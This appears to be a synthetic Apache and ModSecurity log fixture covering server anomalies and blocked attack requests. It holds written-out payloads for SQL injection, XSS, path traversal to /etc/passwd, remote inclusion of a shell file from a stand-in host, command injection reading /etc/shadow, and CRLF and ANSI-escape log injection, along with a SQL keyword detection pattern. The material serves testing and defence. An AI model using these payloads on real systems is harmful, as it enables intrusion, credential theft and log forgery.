+[Wed Apr 01 22:20:10 2026] [debug] mod_headers.c(850): [client 192.168.1.50] header: Unsetting 'Server' header to prevent fingerprinting
+[Wed Apr 01 22:21:44 2026] [debug] mod_proxy_http.c(1902): [client 68.228.3.15] proxy: HTTP: adding X-Forwarded-For: 203.0.113.195
+[Wed Apr 01 22:22:15 2026] [warn] [client 61.138.216.82] AH02418: Multi-valued 'Content-Length' header received; merging values
+[Wed Apr 01 22:23:01 2026] [debug] mod_headers.c(910): [client 195.154.37.122] header: Correcting malformed 'Referer' syntax from 'http//site.com' to 'http://site.com'
+[01/Apr/2026:22:25:12 +0100] "GET /ws/chat HTTP/1.1" 101 - (Upgrade: websocket)
+[Wed Apr 01 22:26:44 2026] [info] [client 222.166.160.184] ALPN: client offered 'h2,http/1.1', server selected 'h2'
+[Wed Apr 01 23:15:09 2026] [error] [client 222.166.160.184] ModSecurity: Access denied with code 403 (phase 2). Pattern match "select|insert|update|delete" at ARGS:id. [id "942100"] [msg "SQL Injection Attack Detected"]
+[Wed Apr 01 23:15:12 2026] [warn] [client 61.138.216.82] ModSecurity: Inbound Anomaly Score Exceeded (Total Score: 15): Last Matched Message: "Outbound Management Console Detection"
+[Wed Apr 01 23:16:44 2026] [debug] mod_security2.c(1044): [client 68.228.3.15] Request body no longer chunked; starting rule inspection (Length: 452 bytes)
+[Wed Apr 01 23:17:01 2026] [error] [client 103.99.0.122] ModSecurity: Access denied with code 403. Message: IP address found in project Honeypot database. [tag "reputation-ip"]
+[01/Apr/2026:23:20:05 +0100] "GET /products.php?id=10' OR '1'='1'-- HTTP/1.1" 403 210
+[01/Apr/2026:23:20:10 +0100] "POST /login.php HTTP/1.1" 403 150 (Payload: user=admin'); DROP TABLE users;--)
+[01/Apr/2026:23:21:44 +0100] "GET /search?q=<script>alert('XSS')</script> HTTP/1.1" 403 450
+[01/Apr/2026:23:22:15 +0100] "GET /view?file=../../../../etc/passwd HTTP/1.1" 403 180
+[01/Apr/2026:23:22:30 +0100] "GET /index.php?page=http://malicious-site.com/shell.txt HTTP/1.1" 403 205
+[01/Apr/2026:23:23:01 +0100] "POST /ping.php HTTP/1.1" 403 140 (Payload: target=127.0.0.1; cat /etc/shadow)
+[Wed Apr 01 23:25:12 2026] [error] [client 195.154.37.122] AH02420: Ambiguous Content-Length and Transfer-Encoding; rejecting request
+[Wed Apr 01 23:26:44 2026] [error] [client 61.138.216.82] request failed: invalid characters in header (detected %0d%0a)
+[Wed Apr 01 23:30:05 2026] [notice] SIGUSR1 received.  Doing graceful restart
+[Wed Apr 01 23:30:10 2026] [notice] Apache/2.4.52 (Ubuntu) configured -- resuming normal operations
+[Wed Apr 01 23:30:10 2026] [notice] Server built: 2022-01-05T12:00:00
+[Wed Apr 01 23:30:15 2026] [info] (60004)Internal error: child process 7842 still did not exit, sending a SIGTERM
+[Wed Apr 01 23:30:15 2026] [debug] mpm_common.c(645): scoreboard is full, or child exit failed
+[Wed Apr 01 23:35:00 2026] [error] piped log program 'bin/rotatelogs /var/log/apache2/access.log 86400' failed unexpectedly
+[Wed Apr 01 23:35:05 2026] [error] (32)Broken pipe: AH00646: Error writing to log file: /var/log/apache2/access.log
+[Wed Apr 01 23:35:10 2026] [crit] (2)No such file or directory: AH00104: out of memory or unable to fork piped logger process
+[Wed Apr 01 23:35:15 2026] [error] (13)Permission denied: AH00091: mod_log_config: failed to open log file
+[Wed Apr 01 23:40:01 2026] [notice] caught SIGTERM, shutting down
+[Wed Apr 01 23:40:05 2026] [debug] slotmem_shm.c(450): attached to slotmem /run/apache2/slotmem_shm_test.shm
+[Wed Apr 01 23:41:22 2026] [warn] (22)Invalid argument: AH00023: Couldn't create accept lock
+[Wed Apr 01 23:45:01 2026] [info] [client 192.168.1.102] AH00569: client sent HTTP/1.1 request without hostname (see RFC2616 section 14.23): /
+[Wed Apr 01 23:46:12 2026] [info] [client 45.33.2.14] AH01382: Request header read timeout
+[Wed Apr 01 23:46:15 2026] [debug] protocol.c(1284): [client 45.33.2.14] Dropping connection due to incomplete request
+[Wed Apr 01 23:47:33 2026] [warn] [client 68.228.3.15] (104)Connection reset by peer: AH01435: Error reading request entity data
+[Wed Apr 01 23:48:05 2026] [error] [client 222.166.160.184] AH02420: Ambiguous Content-Length and Transfer-Encoding; rejecting request
+[Wed Apr 01 23:48:05 2026] [debug] http_filters.c(512): [client 222.166.160.184] Body exists but no Content-Length or Transfer-Encoding
+[Wed Apr 01 23:50:11 2026] [info] [client 103.99.0.122] SSL Library Error: 336151574 error:14094416:SSL routines:ssl3_read_bytes:sslv3 alert certificate unknown
+[Wed Apr 01 23:55:01 2026] [notice] Time has been stepped by 1.204322 seconds. Adjusting internal timers.
+[Wed Apr 01 23:55:10 2026] [error] [client 222.166.160.184] SSL Library Error: 336134258 error:14090086:SSL routines:ssl3_get_server_certificate:certificate verify failed (Reason: Certificate not yet valid)
+[Wed Apr 01 23:56:44 2026] [debug] mod_authnz_jwt.c(412): [client 68.228.3.15] JWT Validation Failed: 'exp' claim (1711993000) is in the past relative to server time (1711993005).
+[Wed Apr 01 23:58:12 2026] [info] [client 103.99.0.122] Request received at 23:58:12
+[Wed Apr 01 23:57:55 2026] [info] [client 103.99.0.122] Request processed at 23:57:55 (Warning: Negative duration detected)
+[Wed Apr 01 23:59:01 2026] [error] (70007)The timeout specified has expired: AH01624: Failed to verify timestamp: Skew exceeds 300s limit.
+[Wed Apr 01 23:59:45 2026] [error] [client 45.33.2.14] user 'guest%0d%0a[Wed Apr 01 23:59:46 2026] [notice] user admin: authentication success for "/admin": client 127.0.0.1' not found
+[Wed Apr 01 23:59:50 2026] [error] [client 45.33.2.14] File does not exist: /var/www/html/                                                                                                                                                                                                                                                                                                                               [Real IP hidden]
+[Wed Apr 01 23:59:55 2026] [error] [client 45.33.2.14] script not found: /cgi-bin/\x1b[2J\x1b[H...[Terminal Cleared]...
+[Thu Apr 02 00:01:10 2026] [crit] [client 45.33.2.14] %0d%0aFATAL: Kernel panic - not syncing: Attempted to kill init!%0d%0a
